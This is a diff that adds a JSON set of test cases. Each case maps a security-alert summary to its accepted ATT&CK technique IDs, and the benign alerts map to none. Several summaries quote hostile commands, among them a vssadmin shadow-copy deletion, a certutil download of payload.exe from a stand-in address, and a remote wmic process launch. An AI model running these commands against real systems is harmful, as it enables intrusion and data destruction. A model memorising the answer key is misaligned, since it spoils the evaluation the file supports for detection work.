@@ -1,0 +1,343 @@
+{
+ "version": 1,
+ "description": "Mapping cases. accepted=[] means no ATT&CK technique should be mapped. 'T1055.*' accepts any sub-technique. Written by one labeller (Claude) from ATT&CK knowledge; to be reviewed by the project owner.",
+ "cases": [
+  {
+   "id": "M01",
+   "alert_type": "Credential dumping from LSASS",
+   "severity": "high",
+   "summary": "Process procdump.exe accessed the memory of lsass.exe on domain controller DC02 and wrote a dump file to C:\\Temp.",
+   "accepted": [
+    "T1003.001",
+    "T1003"
+   ]
+  },
+  {
+   "id": "M02",
+   "alert_type": "Persistence through a scheduled task",
+   "severity": "medium",
+   "summary": "A new scheduled task named Updater was created on WS-12. It runs a script from the user's AppData folder every time the user logs on.",
+   "accepted": [
+    "T1053.005",
+    "T1053"
+   ]
+  },
+  {
+   "id": "M03",
+   "alert_type": "Startup persistence in the registry",
+   "severity": "medium",
+   "summary": "A new value was added under HKCU Software Microsoft Windows CurrentVersion Run on WS-03. It points to an executable in the Temp folder, so it starts at each logon.",
+   "accepted": [
+    "T1547.001",
+    "T1547"
+   ]
+  },
+  {
+   "id": "M04",
+   "alert_type": "Remote Desktop logon to a database server",
+   "severity": "medium",
+   "summary": "The service account svc-backup logged on to SRV-DB01 with Remote Desktop from workstation WS-22. This account has never used Remote Desktop before.",
+   "accepted": [
+    "T1021.001",
+    "T1021",
+    "T1078",
+    "T1078.002"
+   ]
+  },
+  {
+   "id": "M05",
+   "alert_type": "Suspected DNS tunnelling",
+   "severity": "high",
+   "summary": "Host WS-18 sent thousands of DNS TXT queries with long random-looking subdomains of one domain within one hour.",
+   "accepted": [
+    "T1071.004",
+    "T1572",
+    "T1071"
+   ]
+  },
+  {
+   "id": "M06",
+   "alert_type": "Ransomware preparation",
+   "severity": "critical",
+   "summary": "The command vssadmin delete shadows /all /quiet was run on FILE01. Many files were then renamed with a new extension.",
+   "accepted": [
+    "T1490",
+    "T1486"
+   ]
+  },
+  {
+   "id": "M07",
+   "alert_type": "Credential phishing page",
+   "severity": "high",
+   "summary": "A phishing email linked to a fake Microsoft sign-in page. Two users entered their passwords on it before the email was reported.",
+   "accepted": [
+    "T1566.002",
+    "T1566",
+    "T1598.003",
+    "T1598"
+   ]
+  },
+  {
+   "id": "M08",
+   "alert_type": "Large upload to personal cloud storage",
+   "severity": "high",
+   "summary": "Host WS-07 uploaded 3 GB of company files to a personal cloud storage website outside working hours.",
+   "accepted": [
+    "T1567.002",
+    "T1567",
+    "T1048"
+   ]
+  },
+  {
+   "id": "M09",
+   "alert_type": "Kerberoasting",
+   "severity": "high",
+   "summary": "One user account requested service tickets for many service accounts using weak RC4 encryption within a few minutes.",
+   "accepted": [
+    "T1558.003",
+    "T1558"
+   ]
+  },
+  {
+   "id": "M10",
+   "alert_type": "Pass-the-hash activity",
+   "severity": "high",
+   "summary": "An administrator account made NTLM logons from WS-05 to several servers with no earlier interactive logon, all using the same password hash.",
+   "accepted": [
+    "T1550.002",
+    "T1550"
+   ]
+  },
+  {
+   "id": "M11",
+   "alert_type": "Remote command through WMI",
+   "severity": "medium",
+   "summary": "The command wmic /node:SRV-02 process call create was run from WS-09 to start a program on another computer.",
+   "accepted": [
+    "T1047"
+   ]
+  },
+  {
+   "id": "M12",
+   "alert_type": "PsExec-style remote service",
+   "severity": "high",
+   "summary": "A service named PSEXESVC was installed on SRV-04 over SMB shortly after an administrator logon from WS-11.",
+   "accepted": [
+    "T1021.002",
+    "T1569.002",
+    "T1543.003"
+   ]
+  },
+  {
+   "id": "M13",
+   "alert_type": "Web shell on a web server",
+   "severity": "high",
+   "summary": "A new .aspx file appeared in the IIS web root. An external IP address requested it and ran operating system commands through it.",
+   "accepted": [
+    "T1505.003"
+   ]
+  },
+  {
+   "id": "M14",
+   "alert_type": "Security tool disabled",
+   "severity": "high",
+   "summary": "Windows Defender real-time protection was turned off by a PowerShell command on WS-14 just before a new executable ran.",
+   "accepted": [
+    "T1685",
+    "T1685.*"
+   ]
+  },
+  {
+   "id": "M15",
+   "alert_type": "Fake system process name",
+   "severity": "medium",
+   "summary": "A file named svchost.exe was running from C:\\Users\\Public. It has no digital signature.",
+   "accepted": [
+    "T1036.005",
+    "T1036"
+   ]
+  },
+  {
+   "id": "M16",
+   "alert_type": "Suspicious DLL loaded by a signed program",
+   "severity": "medium",
+   "summary": "A signed application in AppData loaded an unsigned DLL from its own folder. The DLL was created a few minutes earlier.",
+   "accepted": [
+    "T1574.001",
+    "T1574"
+   ]
+  },
+  {
+   "id": "M17",
+   "alert_type": "File download with a built-in tool",
+   "severity": "medium",
+   "summary": "The command certutil -urlcache -split -f http://203.0.113.50/payload.exe was run on WS-21 to fetch a file from the internet.",
+   "accepted": [
+    "T1105"
+   ]
+  },
+  {
+   "id": "M18",
+   "alert_type": "Data staged in a password-protected archive",
+   "severity": "high",
+   "summary": "Files from the Finance share were compressed into a password-protected archive on WS-02 shortly before a large outbound transfer.",
+   "accepted": [
+    "T1560.001",
+    "T1560",
+    "T1074.001",
+    "T1074"
+   ]
+  },
+  {
+   "id": "M19",
+   "alert_type": "Internal port scan",
+   "severity": "medium",
+   "summary": "One internal host tried connections to ports 1 to 1024 on every address in the 10.0.2.0/24 network within two minutes.",
+   "accepted": [
+    "T1046"
+   ]
+  },
+  {
+   "id": "M20",
+   "alert_type": "Keystroke capture",
+   "severity": "high",
+   "summary": "An unknown process installed a keyboard hook and wrote the captured keystrokes to a hidden file.",
+   "accepted": [
+    "T1056.001",
+    "T1056"
+   ]
+  },
+  {
+   "id": "M21",
+   "alert_type": "Browser password theft",
+   "severity": "high",
+   "summary": "A process read the Chrome Login Data database and the Local State key file and then sent both files out.",
+   "accepted": [
+    "T1555.003",
+    "T1555"
+   ]
+  },
+  {
+   "id": "M22",
+   "alert_type": "Code injected into another process",
+   "severity": "high",
+   "summary": "An unknown process opened a remote thread in explorer.exe and wrote executable memory into it.",
+   "accepted": [
+    "T1055.*",
+    "T1055"
+   ]
+  },
+  {
+   "id": "M23",
+   "alert_type": "Cron persistence on Linux",
+   "severity": "medium",
+   "summary": "A new cron job was added for the user www-data. It downloads and runs a shell script every 5 minutes.",
+   "accepted": [
+    "T1053.003",
+    "T1053"
+   ]
+  },
+  {
+   "id": "M24",
+   "alert_type": "SSH key added for persistence",
+   "severity": "high",
+   "summary": "A new public key was appended to /root/.ssh/authorized_keys on web01 by a process that does not belong to an administrator.",
+   "accepted": [
+    "T1098.004",
+    "T1098"
+   ]
+  },
+  {
+   "id": "M25",
+   "alert_type": "Cryptocurrency mining",
+   "severity": "medium",
+   "summary": "Server CPU use stayed at 100 percent after an unknown binary started and connected to a mining pool.",
+   "accepted": [
+    "T1496.*",
+    "T1496"
+   ]
+  },
+  {
+   "id": "M26",
+   "alert_type": "Denial of service against a website",
+   "severity": "high",
+   "summary": "The public web server received more than 50,000 requests per second from thousands of addresses and became unavailable.",
+   "accepted": [
+    "T1498.*",
+    "T1499.*",
+    "T1498",
+    "T1499"
+   ]
+  },
+  {
+   "id": "M27",
+   "alert_type": "Hidden mailbox forwarding rule",
+   "severity": "high",
+   "summary": "A hidden inbox rule was created on a user's mailbox. It forwards every message containing the word invoice to an external address.",
+   "accepted": [
+    "T1114.003",
+    "T1114"
+   ]
+  },
+  {
+   "id": "M28",
+   "alert_type": "Malicious USB drive",
+   "severity": "medium",
+   "summary": "A USB drive was connected to WS-30 and an autorun script copied an executable to the computer.",
+   "accepted": [
+    "T1091"
+   ]
+  },
+  {
+   "id": "M29",
+   "alert_type": "Disk wiper",
+   "severity": "critical",
+   "summary": "The master boot record was overwritten on several servers and they no longer start.",
+   "accepted": [
+    "T1561.002",
+    "T1561",
+    "T1485"
+   ]
+  },
+  {
+   "id": "M30",
+   "alert_type": "Cloud access key used from an unusual country",
+   "severity": "high",
+   "summary": "A cloud administrator access key was used from an unusual country to create new virtual machines.",
+   "accepted": [
+    "T1078.004",
+    "T1078",
+    "T1578.002",
+    "T1578"
+   ]
+  },
+  {
+   "id": "N01",
+   "alert_type": "Planned maintenance reboot",
+   "severity": "informational",
+   "summary": "The server rebooted at the planned maintenance time and all services restarted normally.",
+   "accepted": []
+  },
+  {
+   "id": "N02",
+   "alert_type": "Antivirus update",
+   "severity": "informational",
+   "summary": "An antivirus signature update finished successfully on 40 workstations.",
+   "accepted": []
+  },
+  {
+   "id": "N03",
+   "alert_type": "Backup warning",
+   "severity": "low",
+   "summary": "The daily backup job finished with a warning about one locked file.",
+   "accepted": []
+  },
+  {
+   "id": "N04",
+   "alert_type": "Disk space notice",
+   "severity": "low",
+   "summary": "Disk usage on the log server reached 85 percent.",
+   "accepted": []
+  }
+ ]
+}
